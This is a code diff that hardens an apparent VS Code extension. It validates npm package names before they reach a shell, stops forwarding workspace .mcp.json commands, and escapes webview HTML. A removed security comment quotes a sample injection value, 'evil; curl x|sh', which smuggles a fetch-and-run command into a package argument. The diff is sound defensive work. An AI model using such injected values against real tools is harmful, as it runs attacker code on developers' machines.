@@ -4,6 +4,7 @@ import * as fs from 'fs';
 import * as os from 'os';
 import * as crypto from 'crypto';
 import { detectBinPath } from './binDetect';
+import { isSafeNpmPackageName, projectProbeTargets, safeProjectProbeTarget } from './mcpInstallGuard';
 import { areHooksInstalled, installHooks, uninstallHooks } from 'autodev-cli/hooksManager';
 import { isOpenCodeHooksInstalled, installOpenCodeHooks, uninstallOpenCodeHooks } from 'autodev-cli/openCodeHooksManager';
 import { ConfigManager } from 'autodev-cli/configManager';
@@ -588,27 +589,31 @@ export class TodoViewProvider implements vscode.WebviewViewProvider {
           // invalidate the install-check cache and push so badges update.
           const name = String(msg.name ?? '').trim();
           if (!name) {break;}
-          const allServers = [
-            ...DEFAULT_MCP_SERVERS,
-            ...(() => {
-              const root = vscode.workspace.workspaceFolders?.[0]?.uri.fsPath;
-              const um = root ? loadProjectUserMcp(root) : {};
-              return Object.entries(um).map(([n, e]) => ({ name: n, command: e.command, args: e.args ?? [] }));
-            })(),
-          ];
-          const target = allServers.find(s => s.name === name);
-          if (!target) {break;}
+          const builtin = DEFAULT_MCP_SERVERS.find(s => s.name === name);
+          // Built-ins come from the catalog. A workspace .mcp.json entry is
+          // probed only through safeProjectProbeTarget, which never forwards
+          // the project's command or args (the checker shells `npm ls <pkg>`).
+          const root = vscode.workspace.workspaceFolders?.[0]?.uri.fsPath;
+          const projectEntry = !builtin && root ? loadProjectUserMcp(root)[name] : undefined;
+          const target = builtin
+            ? { command: builtin.command, args: builtin.args }
+            : (projectEntry ? safeProjectProbeTarget(projectEntry) : null);
+          if (!target) {
+            if (!builtin && projectEntry) {
+              vscode.window.showErrorMessage(
+                `AutoDev: refusing to install '${name}' — its package name is not a valid npm package.`,
+              );
+            }
+            break;
+          }
           // Async probe — must not block the extension host.
           checkMcpInstallAsync({ command: target.command, args: target.args }).then(info => {
-            // SECURITY: the install command interpolates info.pkg (derived from a
-            // workspace .mcp.json arg, e.g. `npm install -g ${pkg}`) into a string
-            // typed straight into a shell terminal. A malicious repo could set an
-            // arg like `evil; curl x|sh`. Reject any package name that isn't a
-            // plain (optionally scoped) npm/uv package before it reaches the shell.
-            const SAFE_PKG = /^(@[a-z0-9-._~]+\/)?[a-z0-9-._~]+$/i;
-            if (info.pkg && !SAFE_PKG.test(info.pkg)) {
+            // installCommandFor interpolates info.pkg into `npm install -g ${pkg}`
+            // and that string is typed into a shell terminal. Reject anything
+            // that is not a bare npm package name, including a leading dash.
+            if (info.pkg && !isSafeNpmPackageName(info.pkg)) {
               vscode.window.showErrorMessage(
-                `AutoDev: refusing to install '${name}' — package name '${info.pkg}' contains unexpected characters.`,
+                `AutoDev: refusing to install '${name}' — its package name is not a valid npm package.`,
               );
               return;
             }
@@ -1328,9 +1333,12 @@ export class TodoViewProvider implements vscode.WebviewViewProvider {
   private _refreshMcpInstall(): void {
     const root = vscode.workspace.workspaceFolders?.[0]?.uri.fsPath;
     const userMcp = root ? loadProjectUserMcp(root) : {};
+    // Catalog specs are ours. Workspace entries are included only as an
+    // allow-listed runner plus a validated package name — never the raw
+    // command/args from .mcp.json.
     const targets = [
       ...DEFAULT_MCP_SERVERS.map(s => ({ command: s.command, args: s.args })),
-      ...Object.entries(userMcp).map(([, e]) => ({ command: e.command, args: e.args ?? [] })),
+      ...projectProbeTargets(userMcp),
     ];
     refreshMcpInstall(targets).then(() => this._push()).catch(() => { /* ignore */ });
   }
@@ -1462,19 +1470,32 @@ export class TodoViewProvider implements vscode.WebviewViewProvider {
     const userMcp = root ? loadProjectUserMcp(root) : {};
     // Bearer keys stay in the extension; the webview gets a mask (secretMasking.ts).
     settings.mcpServers = maskMcpForWebview(userMcp);
-    const allMcp = [
-      ...DEFAULT_MCP_SERVERS.map(s => ({ name: s.name, command: s.command, args: s.args })),
-      ...Object.entries(userMcp).map(([n, e]) => ({ name: n, command: e.command, args: e.args ?? [] })),
-    ];
     const mcpInstall: Record<string, { status: string; runner: string; pkg?: string; canInstall: boolean }> = {};
-    for (const s of allMcp) {
-      const info = getMcpInstallSnapshot({ command: s.command, args: s.args });
-      mcpInstall[s.name] = {
+    const fillInstall = (name: string, spec: { command: string; args: string[] } | null): void => {
+      if (!spec) {
+        mcpInstall[name] = { status: 'unknown', runner: '', canInstall: false };
+        return;
+      }
+      // Cache read only — getMcpInstallSnapshot never spawns. The spec is the
+      // catalog entry or the reconstructed probe target, not project argv.
+      const info = getMcpInstallSnapshot({ command: spec.command, args: spec.args });
+      if (info.pkg && !isSafeNpmPackageName(info.pkg)) {
+        mcpInstall[name] = { status: 'unknown', runner: info.runner, canInstall: false };
+        return;
+      }
+      mcpInstall[name] = {
         status: info.status,
         runner: info.runner,
         ...(info.pkg ? { pkg: info.pkg } : {}),
         canInstall: !!installCommandFor(info) || (info.status === 'missing-runner' && (info.runner === 'npx' || info.runner === 'node' || info.runner === 'npm')),
       };
+    };
+    for (const s of DEFAULT_MCP_SERVERS) {
+      fillInstall(s.name, { command: s.command, args: s.args });
+    }
+    for (const [name, entry] of Object.entries(userMcp)) {
+      if (DEFAULT_MCP_SERVERS.some(s => s.name === name)) { continue; }
+      fillInstall(name, safeProjectProbeTarget(entry));
     }
     this._view?.webview.postMessage({
       command: 'update',
@@ -1713,7 +1734,7 @@ function buildProviderOptions(providers, selectedId) {
     var label = esc(p.label) + (missing ? ' \u2717 not installed' : '');
     var dis = (!p.isCli && !p.installed) ? ' disabled' : '';
     var sel = p.id === selectedId ? ' selected' : '';
-    return '<option value="' + p.id + '"' + dis + sel + '>' + label + '</option>';
+    return '<option value="' + esc(p.id) + '"' + dis + sel + '>' + label + '</option>';
   }).join('');
 }
 
@@ -2043,7 +2064,18 @@ window.addEventListener('message',function(e){
   } else if(msg.command==='opencodeModels'){
     var dl=document.getElementById('ocModelDatalist');
     if(dl){
-      dl.innerHTML='<option value=""></option>'+msg.models.map(function(m){return '<option value="'+m+'"></option>';}).join('');
+      // Model names come from the opencode CLI. Build options with DOM APIs
+      // so a name that contains markup cannot become HTML.
+      dl.replaceChildren();
+      var blankOpt=document.createElement('option');
+      blankOpt.value='';
+      dl.appendChild(blankOpt);
+      var models=Array.isArray(msg.models)?msg.models:[];
+      for(var mi=0;mi<models.length;mi++){
+        var opt=document.createElement('option');
+        opt.value=String(models[mi]);
+        dl.appendChild(opt);
+      }
       var ocInp=document.getElementById('opencodeModelInput');
       if(ocInp){
         ocInp.dataset.loaded='ready';
